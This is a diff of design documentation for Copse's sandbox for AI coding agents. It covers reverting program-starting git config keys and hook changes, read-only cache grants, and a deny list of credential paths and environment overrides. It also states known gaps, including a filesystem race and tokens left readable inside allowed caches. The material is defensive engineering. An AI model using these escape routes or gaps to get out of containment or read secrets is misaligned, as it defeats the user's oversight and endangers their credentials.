+- **What is reverted.** Any change to agent or hook configuration is reverted: an edit is restored, a
+  new file or directory is removed, a redirected parent is replaced. A guarded directory that
+  appears empty, or holding only `*.sample` hooks as `git init` leaves them, is no change. Git
+  config is compared through git's own parser (`git config --file - --no-includes --null --list`),
+  and a change is reverted only when an entry that can start a program was added, changed or
+  removed. That is an allowlist
+  ([`git-config-policy.ts`](../src/main/project-sandbox/git-config-policy.ts)): upstream tracking,
+  remote refspecs, the URLs of a remote the command adds (`git remote add`), `submodule.*` (built-in
+  update modes only), `user.name`/`user.email`, the exact `git lfs install` filter and inert sections
+  such as `branch`, `color` and `gc` stay; everything else, including `core.fsmonitor`,
+  `core.hooksPath`, `core.sshCommand`, `core.pager`, `core.worktree`, `alias.*`, filter/diff/merge
+  drivers, credential helpers, `include*` and keys git adds in future, is reverted. So is any change
+  to where an existing remote points: `remote.<name>.url` and `pushurl` of a remote that was already
+  configured (set, removed or renamed), `remote.pushDefault`, and `url.*.insteadOf` /
+  `pushInsteadOf`, because scoped network access derives the allowed host from the remote URL and a
+  later approved `git push origin` would otherwise send the workspace to the new host. Only the
+  changed keys are put back, edited by git in a private temp file, so everything else in the file
+  stays; the whole file is restored only when that edit cannot be made or git cannot parse one
+  side. A `.git` directory replaced by a gitdir pointer is removed, not recreated empty, because git
+  would then search parent directories.
+- **How it is reverted.** The revert runs in the sandbox fs worker under the workspace's own write
+  policy ([`workspace-integrity-restore.ts`](../src/main/project-sandbox/workspace-integrity-restore.ts)),
+  so whatever a still-running contained process does to the paths in between, the revert cannot
+  reach further than that process could. Each step also re-checks with `lstat` that every directory
+  above its path is a real directory, skips anything below a step that failed, and writes through an
+  exclusively created temp file with an unpredictable name.
+- **When a revert fails.** The change stays a difference from the baseline instead of becoming it:
+  every later check tries again, the guard outlives the command, and an unsandboxed agent command
+  whose working directory overlaps that workspace is refused with an error naming the paths until
+  the change is undone (or Copse restarts). Copse's own host-side git (its git tools, worktree
+  setup) is not blocked.
+- **How it is reported.** The command's result gets a note naming each path and git key and telling
+  the model to ask the user. A `decision` line with `kind: "workspace-integrity"`, `actor: "system"`
+  records paths and keys, never config values.
+
+Limits: the check cannot tell who made a change, so an edit the user makes outside Copse to a guarded
+file the command could also write, while a contained command runs in that workspace (a long
+foreground command or a background task), is reverted when it ends or an unsandboxed command
+starts; for git config only the program-starting keys are put back. Copse's own host-side writes
+during a contained run count the same way, but the keys it writes (`extensions.worktreeConfig`,
+`branch.*`) are inert. A nested `.envrc` or mise file in a subdirectory is not guarded. Files that
+run only when the user runs the project itself (`package.json` scripts, `conftest.py`,
+`.cargo/config.toml`, `.bundle/config`) are workspace code, not configuration, and are not guarded:
+they run when the project's own build or tests run, which stay contained. Instruction-only
+directories (rules, skills) start no program and are often written on request, so they are not
+guarded either.
+
 For each `node` on `PATH` the sandbox re-allows the binary and the directory holding it. It
 re-allows the directory above `bin` only when that looks like a version install (nvm's
 `versions/node/vX.Y.Z`, a Homebrew Cellar keg): it must hold `lib/node_modules`, must not be home or
@@ -1477,6 +2271,39 @@ directory: Volta (`$VOLTA_HOME/bin`, default `~/.volta/bin`) adds `$VOLTA_HOME/t
 of it adds nothing. Shims that resolve through their manager's whole directory (nodenv, `mise` in
 shim mode) get only the shim directory, so their `node` fails contained and offers to run outside.
 
+It also re-allows, read-only and only when the directory exists, the installed package-manager and
+interpreter caches: Corepack's cache (`$COREPACK_HOME`, else `${XDG_CACHE_HOME:-~/.cache}/node/corepack`,
+plus `~/Library/Caches/node/corepack` on macOS), fnm's `node-versions` and `aliases` (under `$FNM_DIR`, else
+`${XDG_DATA_HOME:-~/.local/share}/fnm`, plus `~/Library/Application Support/fnm` on macOS), `~/.bun/bin`, `~/.pyenv/versions`, and
+`~/.local/share/uv/python`. A Corepack-pinned pnpm or yarn, `bun test`, and a uv or pyenv `.venv`
+whose `bin/python` links into those installs therefore start contained instead of failing and
+offering to run outside. None of these roots is writable (a writable shim on `PATH` would run later
+outside the sandbox), and a root is dropped when it is or contains home, or contains or sits inside
+a credential path (`~/.npmrc`, `~/.yarnrc.yml`, `~/.config/pnpm/rc`, `~/.bunfig.toml`,
+`~/.config/uv`, `~/.pypirc`, `~/.config/pip`, `~/.netrc`), a shared sensitive-path policy credential
+store such as `~/.ssh` or `~/.config/gh`, or Codex/Claude profile data. Copse's user-data, LAN and
+conversation stores are protected at their configured locations; its managed Corepack cache stays
+eligible. Credential-store aliases are resolved too, so linking a credential directory into a cache
+does not make its canonical contents eligible. These checks also apply to cache-root aliases.
+Read grants use the checked canonical destination, so replacing the original alias cannot redirect
+a later ASRT normalization. Replacing the canonical path or an ancestor before profile construction
+still races; this check does not pin filesystem identity atomically.
+Known credential-location overrides checked in both the host and child environment are
+`CODEX_HOME`, `CLAUDE_CONFIG_DIR`, `CLAUDE_SECURESTORAGE_CONFIG_DIR`, `GH_CONFIG_DIR`,
+`DOCKER_CONFIG`, `GNUPGHOME`, `AWS_SHARED_CREDENTIALS_FILE`, `AWS_CONFIG_FILE`,
+`GOOGLE_APPLICATION_CREDENTIALS`, `CLOUDSDK_CONFIG`, `NPM_CONFIG_USERCONFIG`,
+`npm_config_userconfig`, `PIP_CONFIG_FILE`, each `KUBECONFIG` entry, XDG credential locations under
+`XDG_CONFIG_HOME`, Cargo credential/config files under `CARGO_HOME`, and Copse stores resolved
+through `COPSE_DIR`, `COPSE_PANEL_USER_DATA` and `COPSE_WORKSPACE_DIR`. This is a bounded known-store
+policy, not arbitrary secret discovery; unclassified data inside an allowed cache remains readable.
+
+Everything inside an allowed root is readable, so a pyenv or conda prefix's own `pip.conf`, `pip.ini`, or `.condarc`
+can carry an index or channel token, and a contained command can read it. That is accepted, because
+the sandbox cannot deny a file pattern inside a read-only tree on both platforms (bubblewrap binds
+concrete paths). Keep such tokens in the user-level files above, which stay denied. Shells in a
+worktree with a valid preparation plan point `COREPACK_HOME` at Copse's Corepack cache only after
+preparation has stamped the worktree; before that, Copse's cache is empty, so they keep the user's.
+
 - `permission-policy.ts`: pure permission decisions, MCP decisions, outside-sandbox classification,
   and prompt-body formatting.
 - `@copse/shell-guard` (`packages/shell-guard/`): the deterministic classifiers, host-free.
@@ -1485,8 +2312,8 @@ shim mode) get only the shim directory, so their `node` fails contained and offe
   (the Guarded YOLO harm gate), `read-outside-project.ts` (read-shape proof and refusals),
   `gh-argv.ts` (GitHub CLI shapes), `command-routing.ts` (trusted-command routing). The
   `src/main/services/security/` files of the same names re-export them and bind the two facts
-  only the app knows through `shell-guard-environment.ts`: the read-only chat-store mount and
-  the scratch directories configured ACP agents declare. Docker run/pull/push and Apple
+  the app knows through `shell-guard-environment.ts`: read-only mounts, authoritative scratch
+  roots, and filesystem proof for supported symbolic links. Docker run/pull/push and Apple
   container run/image pull/image push are hard-external; read-only list/inspect/status commands
   remain sandbox-scoped.
 - `github/gh-api-read.ts` and `git-fetch-origin.ts`: validation and argv construction for the
